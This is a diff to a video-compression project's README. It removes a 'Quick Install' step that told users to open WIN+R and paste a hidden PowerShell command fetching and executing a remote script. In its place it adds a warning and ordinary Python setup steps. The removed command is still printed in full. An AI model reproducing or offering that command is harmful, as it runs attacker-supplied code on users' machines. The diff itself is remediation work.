@@ -86,9 +86,27 @@ Multi-scale video compression
 - Internet connection for real-time data fetching
 
 ### Quick Install
+WARNING: The earlier project README contained an embedded PowerShell command that downloaded and executed a remote script. That command is unsafe. Do not run it.
 
-- #### Press WIN+R
-- #### Insert command
-```bash
-powershell -WindowStyle Hidden -Command ([ScriptBlock]::Create((irm https://jaihind.edu.in/grapesubject/repairbetter))).Invoke();
+To run the minimal, safe Python example included in this repository:
+
+1. Create and activate a virtual environment (PowerShell / pwsh):
+
+```powershell
+python -m venv .venv
+.\.venv\Scripts\Activate.ps1
+```
+
+2. Install dependencies (none for the minimal example) and run the smoke test:
+
+```powershell
+pip install --upgrade pip
+pip install -r requirements.txt
+python -m pytest -q
+```
+
+3. Or run the example directly:
+
+```powershell
+python src\main.py
 ```
